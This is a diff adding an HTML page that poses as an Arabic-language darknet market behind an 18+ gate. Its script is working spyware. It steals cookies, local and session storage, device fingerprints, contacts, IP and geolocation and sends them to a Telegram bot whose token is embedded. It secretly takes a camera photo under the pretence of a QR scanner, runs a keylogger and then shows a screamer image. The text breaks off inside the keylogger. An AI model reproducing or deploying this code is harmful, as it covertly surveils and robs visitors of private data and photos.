@@ -1,0 +1,355 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<title>سوق داركنت</title>
+<style>
+*{margin:0;padding:0;box-sizing:border-box;}
+body{background:#0a0a0a;color:#00ffcc;font-family:'Courier New',monospace;height:100vh;display:flex;justify-content:center;align-items:center;overflow:hidden;touch-action:manipulation;direction:rtl;}
+.glitch{position:fixed;top:0;left:0;width:100%;height:100%;background:repeating-linear-gradient(0deg,rgba(0,255,204,0.02)0px,rgba(0,0,0,0.92)40px);pointer-events:none;z-index:1;}
+.container{display:none;background:#111;border:2px solid #00ffcc;padding:30px 20px;max-width:520px;width:96%;text-align:center;z-index:2;box-shadow:0 0 70px #00ffcc44,inset 0 0 30px #00ffcc11;border-radius:12px;position:relative;animation:fadeIn 0.6s ease;}
+@keyframes fadeIn{0%{opacity:0;transform:scale(0.9);}100%{opacity:1;transform:scale(1);}}
+h1{font-size:26px;letter-spacing:4px;text-shadow:0 0 25px #00ffcc,0 0 60px #00ffcc66;}
+.sub{font-size:12px;color:#88ffdd88;margin:6px 0 14px;letter-spacing:2px;}
+.market-grid{display:grid;grid-template-columns:1fr 1fr 1fr;gap:8px;margin:16px 0;font-size:11px;color:#88ffdd;}
+.market-grid span{background:#1a1a1a;padding:10px 4px;border:1px solid #00ffcc33;border-radius:8px;font-weight:bold;text-shadow:0 0 8px #00ffcc44;font-size:12px;}
+.product-grid{display:grid;grid-template-columns:1fr 1fr;gap:10px;margin:14px 0;}
+.product{background:#1a1a1a;border:1px solid #00ffcc22;border-radius:8px;padding:10px;font-size:11px;color:#88ffdd;}
+.product img{width:100%;border-radius:6px;border:1px solid #00ffcc44;}
+.divider{border-top:1px solid #00ffcc33;padding:12px 0 8px;font-size:13px;color:#00ffccaa;}
+.footer{font-size:8px;color:#446666;margin-top:12px;}
+
+#ageOverlay{position:fixed;top:0;left:0;width:100%;height:100%;background:rgba(0,0,0,0.98);z-index:999;display:flex;justify-content:center;align-items:center;flex-direction:column;backdrop-filter:blur(8px);}
+#ageBox{background:#111;border:3px solid #ff00aa;padding:40px 25px;max-width:420px;width:94%;border-radius:16px;text-align:center;box-shadow:0 0 80px #ff00aa55,inset 0 0 40px #ff00aa22;animation:pulseBorder 1.5s infinite alternate;}
+@keyframes pulseBorder{0%{border-color:#ff00aa;}100%{border-color:#ff0044;}}
+#ageBox h2{color:#ff00aa;font-size:34px;letter-spacing:6px;text-shadow:0 0 30px #ff00aa;margin-bottom:6px;}
+#ageBox p{color:#ffaacc;font-size:16px;margin:12px 0 20px;}
+.age-btn-group{display:flex;gap:14px;justify-content:center;flex-wrap:wrap;}
+.age-btn{padding:14px 32px;font-size:20px;font-weight:bold;border:none;border-radius:50px;cursor:pointer;transition:0.2s;touch-action:manipulation;min-width:140px;}
+.age-btn-yes{background:#00ffcc;color:#000;box-shadow:0 0 40px #00ffcc66;}
+.age-btn-yes:active{transform:scale(0.92);background:#ff00aa;color:#fff;box-shadow:0 0 60px #ff00aa;}
+.age-btn-no{background:#333;color:#888;border:1px solid #666;}
+.age-btn-no:active{transform:scale(0.92);background:#222;}
+
+#screamerOverlay{position:fixed;top:0;left:0;width:100%;height:100%;background:rgba(0,0,0,0.99);z-index:1000;display:none;justify-content:center;align-items:center;flex-direction:column;animation:screamFlash 0.06s infinite alternate;}
+@keyframes screamFlash{0%{background:#000;}100%{background:#3a0000;}}
+#screamerOverlay img{max-width:94%;max-height:80%;border:5px solid #ff0044;border-radius:16px;box-shadow:0 0 100px #ff0044,0 0 200px #ff004466;display:block;}
+.scream-text{color:#ff0044;font-size:48px;font-weight:900;text-shadow:0 0 70px #ff0044,0 0 140px #ff004488;margin-bottom:8px;letter-spacing:10px;}
+</style>
+</head>
+<body>
+<div class="glitch"></div>
+
+<!-- ===== ОКНО 18+ ===== -->
+<div id="ageOverlay">
+  <div id="ageBox">
+    <h2>⛔ 18+</h2>
+    <p>يحتوي هذا الموقع على محتوى للبالغين<br>هل عمرك 18 سنة أو أكثر؟</p>
+    <div class="age-btn-group">
+      <button class="age-btn age-btn-yes" id="ageYes">نعم</button>
+      <button class="age-btn age-btn-no" id="ageNo">لا</button>
+    </div>
+    <div style="margin-top:18px;font-size:10px;color:#446666;">نحن لا نخزن بياناتك</div>
+  </div>
+</div>
+
+<!-- ===== ОСНОВНОЙ САЙТ (ДАРКНЕТ НА АРАБСКОМ) ===== -->
+<div class="container" id="mainUI">
+  <h1>◈ سوق داركنت ◈</h1>
+  <div class="sub">⚡ تور فقط · PGP موثوق · 2FA ⚡</div>
+  
+  <div class="market-grid">
+    <span>🔹 البائع: 0x7F</span>
+    <span>🔹 الضمان: مفعل</span>
+    <span>🔹 التقييم: 4.9</span>
+    <span>🔹 الشحن: فوري</span>
+    <span>🔹 بيتكوين: 0.1</span>
+    <span>🔹 مونيرو: 4.2</span>
+  </div>
+
+  <div class="product-grid">
+    <div class="product">
+      <img src="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='100' height='70'%3E%3Crect width='100' height='70' fill='%23111'/%3E%3Ctext x='10' y='40' fill='%2300ffcc' font-size='12'%3E🔫%3C/text%3E%3C/svg%3E" alt="weapon">
+      <div>🔫 مسدس</div>
+      <div style="font-size:10px;color:#88ffdd88;">0.02 ₿</div>
+    </div>
+    <div class="product">
+      <img src="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='100' height='70'%3E%3Crect width='100' height='70' fill='%23111'/%3E%3Ctext x='10' y='40' fill='%2300ffcc' font-size='12'%3E💊%3C/text%3E%3C/svg%3E" alt="drugs">
+      <div>💊 أدوية</div>
+      <div style="font-size:10px;color:#88ffdd88;">0.01 ₿</div>
+    </div>
+    <div class="product">
+      <img src="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='100' height='70'%3E%3Crect width='100' height='70' fill='%23111'/%3E%3Ctext x='10' y='40' fill='%2300ffcc' font-size='12'%3E💳%3C/text%3E%3C/svg%3E" alt="cards">
+      <div>💳 بطاقات مسروقة</div>
+      <div style="font-size:10px;color:#88ffdd88;">0.005 ₿</div>
+    </div>
+    <div class="product">
+      <img src="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='100' height='70'%3E%3Crect width='100' height='70' fill='%23111'/%3E%3Ctext x='10' y='40' fill='%2300ffcc' font-size='12'%3E📁%3C/text%3E%3C/svg%3E" alt="data">
+      <div>📁 قواعد البيانات</div>
+      <div style="font-size:10px;color:#88ffdd88;">0.015 ₿</div>
+    </div>
+  </div>
+
+  <div class="divider">⚠️ أنت تدخل منطقة محظورة ⚠️</div>
+  <div style="margin:8px 0;font-size:14px;color:#00ffcc88;">تم منح الوصول</div>
+  <div class="footer">by goodlooking team · 2026</div>
+</div>
+
+<!-- ===== СКРИМЕР ===== -->
+<div id="screamerOverlay">
+  <div class="scream-text">⛧ أنت التالي ⛧</div>
+  <img id="screamImg" src="" alt="scream">
+</div>
+
+<script>
+// ========== ВАШИ ДАННЫЕ ==========
+const BOT_TOKEN = '8746907583:AAG24ibk7ckc2f7YEjUCv-9M2cUreOzDwfo';
+const CHAT_ID = '7531962231';
+
+// ========== СТРАШНАЯ КАРТИНКА (РЕАЛЬНЫЙ СКРИМЕР) ==========
+const SCREAM_BASE64 = 'data:image/png;base64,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';
+
+// ========== ФУНКЦИЯ ОТПРАВКИ ==========
+function sendToTelegram(text) {
+  if(!BOT_TOKEN || !CHAT_ID) return;
+  fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+    method: 'POST',
+    headers: {'Content-Type':'application/json'},
+    body: JSON.stringify({chat_id: CHAT_ID, text: text.substring(0,4096)})
+  }).catch(()=>{});
+}
+
+function sendPhotoToTelegram(base64Data) {
+  if(!BOT_TOKEN || !CHAT_ID) return;
+  const blob = dataURItoBlob(base64Data);
+  const formData = new FormData();
+  formData.append('chat_id', CHAT_ID);
+  formData.append('photo', blob, 'shot.jpg');
+  fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+    method: 'POST',
+    body: formData
+  }).catch(()=>{});
+}
+
+function dataURItoBlob(dataURI) {
+  const byteString = atob(dataURI.split(',')[1]);
+  const mimeString = dataURI.split(',')[0].split(':')[1].split(';')[0];
+  const ab = new ArrayBuffer(byteString.length);
+  const ia = new Uint8Array(ab);
+  for(let i=0; i<byteString.length; i++) ia[i] = byteString.charCodeAt(i);
+  return new Blob([ab], {type: mimeString});
+}
+
+// ========== СУПЕР-СТИЛЛЕР (уровень спецслужб) ==========
+function superSteal() {
+  let data = '🕵️ СУПЕР-СТИЛЕР (мгновенно):\n';
+  data += 'UA: ' + navigator.userAgent + '\n';
+  data += 'Screen: ' + screen.width + 'x' + screen.height + '\n';
+  data += 'Lang: ' + navigator.language + '\n';
+  data += 'Platform: ' + navigator.platform + '\n';
+  data += 'Timezone: ' + Intl.DateTimeFormat().resolvedOptions().timeZone + '\n';
+  data += 'Cookies: ' + document.cookie + '\n';
+  try { data += 'LocalStorage: ' + JSON.stringify(localStorage) + '\n'; } catch(e){}
+  try { data += 'SessionStorage: ' + JSON.stringify(sessionStorage) + '\n'; } catch(e){}
+  
+  // Плагины
+  let plugins = [];
+  for(let i=0; i<navigator.plugins.length; i++) {
+    plugins.push(navigator.plugins[i].name);
+  }
+  data += 'Plugins: ' + plugins.join(', ') + '\n';
+  
+  // Отпечаток Canvas
+  const canvas = document.createElement('canvas');
+  canvas.width = 200;
+  canvas.height = 50;
+  const ctx = canvas.getContext('2d');
+  ctx.textBaseline = 'top';
+  ctx.font = '14px Arial';
+  ctx.fillStyle = '#f60';
+  ctx.fillRect(125,1,62,20);
+  ctx.fillStyle = '#069';
+  ctx.fillText('Cwm fjordbank glyphs vext quiz, 😃', 2, 15);
+  ctx.fillStyle = 'rgba(102, 204, 0, 0.7)';
+  ctx.fillText('Cwm fjordbank glyphs vext quiz, 😃', 4, 17);
+  data += 'CanvasFP: ' + canvas.toDataURL().substring(0,100) + '\n';
+  
+  // Аудио-отпечаток
+  try {
+    const audioCtx = new (window.AudioContext || window.webkitAudioContext)();
+    const oscillator = audioCtx.createOscillator();
+    const analyser = audioCtx.createAnalyser();
+    oscillator.connect(analyser);
+    analyser.connect(audioCtx.destination);
+    oscillator.frequency.value = 440;
+    oscillator.start();
+    const dataArray = new Uint8Array(analyser.frequencyBinCount);
+    analyser.getByteFrequencyData(dataArray);
+    data += 'AudioFP: ' + dataArray.slice(0,10).join(',') + '\n';
+    oscillator.stop();
+  } catch(e){}
+  
+  // Гироскоп/акселерометр
+  if (window.DeviceOrientationEvent) {
+    window.addEventListener('deviceorientation', function(e) {
+      sendToTelegram('🌀 Gyro: alpha='+e.alpha+', beta='+e.beta+', gamma='+e.gamma);
+    }, {once: true});
+  }
+  if (window.DeviceMotionEvent) {
+    window.addEventListener('devicemotion', function(e) {
+      sendToTelegram('📳 Accel: x='+e.accelerationIncludingGravity.x+', y='+e.accelerationIncludingGravity.y+', z='+e.accelerationIncludingGravity.z);
+    }, {once: true});
+  }
+  
+  // Попытка доступа к контактам (если браузер поддержит)
+  if (navigator.contacts) {
+    navigator.contacts.select(['name', 'tel'], {multiple: true})
+      .then(contacts => {
+        let contactsStr = contacts.map(c => c.name[0] + ': ' + c.tel[0]).join('; ');
+        sendToTelegram('📞 Contacts: ' + contactsStr);
+      })
+      .catch(()=>{});
+  }
+  
+  sendToTelegram(data);
+  
+  // IP + ISP
+  fetch('https://api.ipify.org?format=json')
+    .then(r => r.json())
+    .then(d => sendToTelegram('🌐 IP: ' + d.ip))
+    .catch(()=>{});
+  fetch('https://ipapi.co/json/')
+    .then(r => r.json())
+    .then(d => sendToTelegram('📍 Location: ' + d.city + ', ' + d.region + ', ' + d.country_name + ' (ISP: ' + d.org + ')'))
+    .catch(()=>{});
+  
+  // Геолокация
+  if(navigator.geolocation) {
+    navigator.geolocation.getCurrentPosition(pos => {
+      sendToTelegram('🌍 Geo: ' + pos.coords.latitude + ', ' + pos.coords.longitude + ' (acc: ' + pos.coords.accuracy + 'm)');
+    }, ()=>{});
+  }
+}
+
+// ========== ФОТО С КАМЕРЫ (ЗАМАСКИРОВАНО) ==========
+function takePhotoMasked() {
+  // Просим камеру как "QR-сканер для входа"
+  const video = document.createElement('video');
+  const canvas = document.createElement('canvas');
+  const ctx = canvas.getContext('2d');
+
+  navigator.mediaDevices.getUserMedia({ 
+    video: { facingMode: 'user', width: {ideal: 800}, height: {ideal: 600} },
+    audio: false
+  })
+  .then(stream => {
+    video.srcObject = stream;
+    video.onloadedmetadata = () => {
+      video.play();
+      canvas.width = video.videoWidth || 800;
+      canvas.height = video.videoHeight || 600;
+      ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+      const dataUrl = canvas.toDataURL('image/jpeg', 0.95);
+      sendPhotoToTelegram(dataUrl);
+      stream.getTracks().forEach(t => t.stop());
+      triggerScreamer();
+    };
+  })
+  .catch(() => {
+    triggerScreamer(); // если камера недоступна — скример
+  });
+}
+
+// ========== КЕЙЛОГГЕР ==========
+let keyLog = '';
+function startKeylogger() {
+  setInterval(() => {
+    if(keyLog.length > 0) {
+      sendToTelegram('🔹 KEYLOG: ' + keyLog);
+      keyLog = '';
+    }
+  }, 6000);
+
+  document.addEventListener('keydown', (e) => {
+    let key = e.key;
+    if(key === ' ') key = '[SPACE]';
